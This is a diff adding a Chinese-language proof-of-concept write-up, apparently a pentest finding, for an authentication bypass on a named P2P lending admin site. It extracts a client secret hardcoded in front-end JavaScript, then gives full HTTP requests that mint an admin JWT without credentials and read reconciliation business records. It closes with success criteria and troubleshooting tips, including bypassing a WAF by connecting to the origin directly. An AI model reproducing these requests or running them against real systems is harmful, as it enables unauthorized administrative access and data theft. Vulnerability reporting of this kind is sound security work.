@@ -1,0 +1,32 @@
+## 前置条件
+- 无需任何账号/登录态。
+- client_id=wanxin-p2p-web-admin、client_secret=itcastb、domain=b 硬编码在前端静态资源，匿名可下载提取。
+- 定位硬编码：GET /static/js/chunk-4d8b62b8.771f2b37.js（或全局搜索 client_secret）含 client_id:"wanxin-p2p-web-admin",client_secret:"itcastb",grant_type:"password",domain:"b"。
+
+## 请求/命令
+```
+# A) 签发管理员 JWT（client_credentials 免用户名密码）
+POST https://wanxinp2p-admin-java.itheima.net/prod-api/uaa/oauth/token
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=client_credentials&client_id=wanxin-p2p-web-admin&client_secret=itcastb&domain=b
+
+# 响应 200：{"access_token":"<JWT>","token_type":"bearer","expires_in":7199,"scope":"read","code":0}
+# JWT payload.authorities = [ROLE_API, ROLE_CONSUMER, ROLE_ADMIN]
+
+# B) 非预期读取对账业务数据
+POST https://wanxinp2p-admin-java.itheima.net/prod-api/reconciliation/m/results/q?pageNo=1&pageSize=10
+Authorization: Bearer <access_token>
+
+# 响应 200：{"code":0,"msg":"","result":{"content":[{"id":158,"verifyDate":"2020-07-09","result":1,...}],"total":150}}
+```
+
+## 判据
+- A 包 HTTP 200 且 body 含 access_token，解码 payload 的 authorities 数组包含 ROLE_ADMIN 即认证绕过成立。
+- B 包 HTTP 200 且 result.total>0（本例 150 条）即非预期数据读取成立。
+
+## 失败常见原因
+1. domain 参数缺失或不匹配 → 授权域校验失败，补 domain=b。
+2. client_secret 已轮换 → 回前端重新提取 chunk JS 内的 client_secret。
+3. 网关关闭 client_credentials 授权 → 返回 invalid_client / unauthorized_client。
+4. 代理出口被 WAF 拦 → 加 curl -sk --noproxy '*' 直连源站。
